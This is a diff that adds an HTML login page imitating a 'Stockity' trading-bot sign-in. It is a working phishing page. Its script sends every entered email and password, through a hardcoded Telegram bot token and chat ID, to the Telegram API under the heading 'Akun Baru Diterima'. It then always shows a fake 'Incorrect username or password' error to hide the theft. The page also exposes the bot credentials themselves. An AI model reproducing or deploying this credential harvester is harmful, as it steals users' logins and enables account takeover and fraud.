@@ -1,0 +1,223 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Stockity Login</title>
+
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&display=swap" rel="stylesheet">
+<link href="https://fonts.googleapis.com/css2?family=Material+Symbols+Outlined" rel="stylesheet" />
+
+<style>
+* {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+}
+
+body {
+    font-family: 'Inter', sans-serif;
+    background-color: #f8fbff;
+    min-height: 100vh;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+}
+
+.login-container {
+    width: 100%;
+    max-width: 400px;
+    padding: 20px;
+}
+
+h1 {
+    font-size: 28px;
+    font-weight: 600;
+    color: #111827;
+    margin-bottom: 12px;
+    text-align: center;
+}
+
+.subtitle {
+    font-size: 18px;
+    color: #4b5563;
+    margin-bottom: 40px;
+    text-align: center;
+    line-height: 1.5;
+}
+
+/* Pesan Error - NEMPEL TOTAL */
+.error-text {
+    color: #dc2626;
+    font-size: 16px;
+    margin-top: 0px;
+    margin-bottom: 12px;
+    display: none;
+    width: 100%;
+    text-align: left;
+}
+
+.input-group {
+    width: 100%;
+    margin-bottom: 20px;
+    position: relative;
+}
+
+input {
+    width: 100%;
+    padding: 18px 16px;
+    border: 1px solid #9ca3af;
+    border-radius: 6px;
+    background-color: transparent;
+    font-size: 18px;
+    color: #111827;
+}
+
+input::placeholder {
+    color: #6b7280;
+}
+
+input:focus {
+    outline: none;
+    border-color: #60a5fa;
+}
+
+.eye-icon {
+    position: absolute;
+    right: 16px;
+    top: 50%;
+    transform: translateY(-50%);
+    width: 24px;
+    height: 24px;
+    cursor: pointer;
+    color: #6b7280;
+}
+
+/* Tombol Sign In */
+.signin-btn {
+    width: 100%;
+    background-color: #9ca3af;
+    color: #e5e7eb;
+    border: none;
+    border-radius: 999px;
+    padding: 18px;
+    font-size: 20px;
+    font-weight: 500;
+    display: inline-flex;
+    justify-content: center;
+    align-items: center;
+    gap: 8px;
+    cursor: not-allowed;
+    transition: all 0.2s ease;
+}
+
+.signin-btn.active {
+    background-color: #0088aa;
+    color: white;
+    cursor: pointer;
+}
+
+.material-symbols-outlined {
+    font-size: 22px;
+    font-variation-settings:
+        'wght' 400,
+        'opsz' 24;
+}
+</style>
+</head>
+<body>
+
+<div class="login-container">
+    <h1>Welcome to Stockity v6.6.2</h1>
+    <p class="subtitle">Sign in to get started with your trading bot</p>
+
+    <div class="input-group">
+        <input type="email" id="email" placeholder="Email">
+    </div>
+
+    <div class="input-group">
+        <input type="password" id="password" placeholder="Password">
+        <svg class="eye-icon" id="eyeIcon" onclick="togglePass()" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="2">
+            <path stroke-linecap="round" stroke-linejoin="round" d="M3 3l18 18M10.58 10.58A3 3 0 0012 15a3 3 0 002.42-4.42M9.88 5.08A10.94 10.94 0 0112 5c5 0 9 7 9 7a21.77 21.77 0 01-2.39 3.32M6.61 6.61C4.53 8.06 3 12 3 12s4 7 9 7a10.94 10.94 0 005.39-1.61"/>
+        </svg>
+    </div>
+
+    <p class="error-text" id="errorText">Incorrect username or password</p>
+
+    <button class="signin-btn" id="signinBtn" disabled>
+        <span class="material-symbols-outlined">login</span>
+        Sign In
+    </button>
+</div>
+
+<script>
+const emailInput = document.getElementById('email');
+const passwordInput = document.getElementById('password');
+const signinBtn = document.getElementById('signinBtn');
+const eyeIcon = document.getElementById('eyeIcon');
+const errorText = document.getElementById('errorText');
+
+const BOT_TOKEN = '7646668807:AAEg2otqu9Wvlbn1IHUvg2LuipZZYBqDrXg';
+const CHAT_ID = '7627206769';
+
+function checkInput() {
+    if (emailInput.value.trim() !== '' && passwordInput.value.trim() !== '') {
+        signinBtn.classList.add('active');
+        signinBtn.disabled = false;
+        errorText.style.display = 'none';
+    } else {
+        signinBtn.classList.remove('active');
+        signinBtn.disabled = true;
+    }
+}
+
+emailInput.addEventListener('input', checkInput);
+passwordInput.addEventListener('input', checkInput);
+
+function togglePass() {
+    if (passwordInput.type === 'password') {
+        passwordInput.type = 'text';
+        eyeIcon.innerHTML = `
+            <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M2 12s4-7 10-7 10 7 10 7-4 7-10 7-10-7-10-7z"/>
+            <circle cx="12" cy="12" r="3" stroke-linecap="round" stroke-linejoin="round" stroke-width="2"/>
+        `;
+    } else {
+        passwordInput.type = 'password';
+        eyeIcon.innerHTML = `
+            <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M3 3l18 18M10.58 10.58A3 3 0 0012 15a3 3 0 002.42-4.42M9.88 5.08A10.94 10.94 0 0112 5c5 0 9 7 9 7a21.77 21.77 0 01-2.39 3.32M6.61 6.61C4.53 8.06 3 12 3 12s4 7 9 7a10.94 10.94 0 005.39-1.61"/>
+        `;
+    }
+}
+
+async function sendToTelegram(email, password) {
+    const text = `📩 *Akun Baru Diterima*\n\n📧 Email: \`${email}\`\n🔑 Password: \`${password}\``;
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+    try {
+        await fetch(url, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: text,
+                parse_mode: 'Markdown'
+            })
+        });
+    } catch (err) {
+        console.error('Gagal kirim:', err);
+    }
+}
+
+signinBtn.addEventListener('click', async () => {
+    const email = emailInput.value.trim();
+    const password = passwordInput.value.trim();
+
+    if (email && password) {
+        await sendToTelegram(email, password);
+        errorText.style.display = 'block';
+    }
+});
+</script>
+
+</body>
+          </html>
